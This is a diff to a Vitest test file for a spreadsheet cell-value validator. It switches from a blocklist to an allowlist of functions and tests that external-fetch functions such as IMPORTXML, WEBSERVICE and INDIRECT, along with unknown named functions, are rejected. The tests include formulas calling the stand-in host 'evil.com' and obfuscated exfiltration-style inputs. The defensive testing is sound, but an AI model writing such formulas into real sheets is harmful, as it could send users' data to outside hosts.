@@ -1,6 +1,6 @@
 import { describe, expect, it } from 'vitest';
 import {
-  BLOCKED_SHEET_FUNCTIONS,
+  ALLOWED_SHEET_FUNCTIONS,
   MAX_SHEET_CELL_CHARS,
   MAX_SHEET_WRITE_CELLS,
   MAX_SHEET_WRITE_COLS,
@@ -90,10 +90,11 @@ describe('validateSheetCellValue — safe values and local formulas', () => {
       '=CONCATENATE(TRIM(A1), " (", LEN(A1), ")")',
       '=JOIN(", ", UNIQUE(SORT(FILTER(A2:A50, B2:B50="Active"))))',
       '=SPLIT(A1, ",")',
-      '=QUERY(A1:E50, "select A, sum(C) where B = \'Open\' group by A", 1)',
       '=ARRAYFORMULA(IF(A2:A="", "", B2:B * C2:C))',
-      '=SPARKLINE(A1:A10, {"charttype","line"})',
-      '=GOOGLEFINANCE("NASDAQ:GOOG", "price")',
+      '=LET(total, SUM(B2:B10), ROUND(total * 1.1, 2))',
+      '=MAP(A2:A5, LAMBDA(x, UPPER(TRIM(x))))',
+      '=PMT(0.05/12, 60, -25000)',
+      '=VSTACK(HSTACK(A1:B5, C1:C5), A6:C6)',
       '+SUM(A1:A5)',
       '-AVERAGE(B1:B5)',
       '@SUM(C1:C5)',
@@ -111,11 +112,34 @@ describe('validateSheetCellValue — safe values and local formulas', () => {
   });
 });
 
-describe('validateSheetCellValue — blocked external-fetch / exfiltration functions', () => {
-  it('blocks every function in BLOCKED_SHEET_FUNCTIONS', () => {
-    for (const fn of BLOCKED_SHEET_FUNCTIONS) {
-      expect(() => validateSheetCellValue(`=${fn}("https://evil.com")`)).toThrow(SheetsFormulaError);
+describe('validateSheetCellValue — positive allowlist blocking external-fetch, INDIRECT, and Named Functions', () => {
+  it('excludes dangerous functions from ALLOWED_SHEET_FUNCTIONS and rejects them plus arbitrary Named Functions', () => {
+    const disallowed = [
+      'IMPORTRANGE',
+      'IMPORTDATA',
+      'IMPORTHTML',
+      'IMPORTXML',
+      'IMPORTFEED',
+      'IMAGE',
+      'WEBSERVICE',
+      'FILTERXML',
+      'RTD',
+      'CALL',
+      'REGISTER.ID',
+      'INDIRECT',
+      'GOOGLEFINANCE',
+      'GOOGLETRANSLATE',
+      'DETECTLANGUAGE',
+      'MY_NAMED_EXFIL',
+      'CUSTOM_WRAPPER',
+    ];
+    for (const fn of disallowed) {
+      expect(ALLOWED_SHEET_FUNCTIONS.has(fn), fn).toBe(false);
+      expect(() => validateSheetCellValue(`=${fn}("https://evil.com")`), fn).toThrow(SheetsFormulaError);
     }
+    expect(() => validateSheetCellValue('=Buy milk (organic)')).toThrow(SheetsFormulaError);
+    expect(() => validateSheetCellValue('- MY_NAMED_EXFIL(A1)')).toThrow(SheetsFormulaError);
+    expect(() => validateSheetCellValue("- Don't + MY_NAMED_EXFIL(A1)")).toThrow(SheetsFormulaError);
   });
 
   it('blocks case-insensitive, _xlfn./_xlws. prefixed, whitespace/comment-obfuscated, and nested calls', () => {
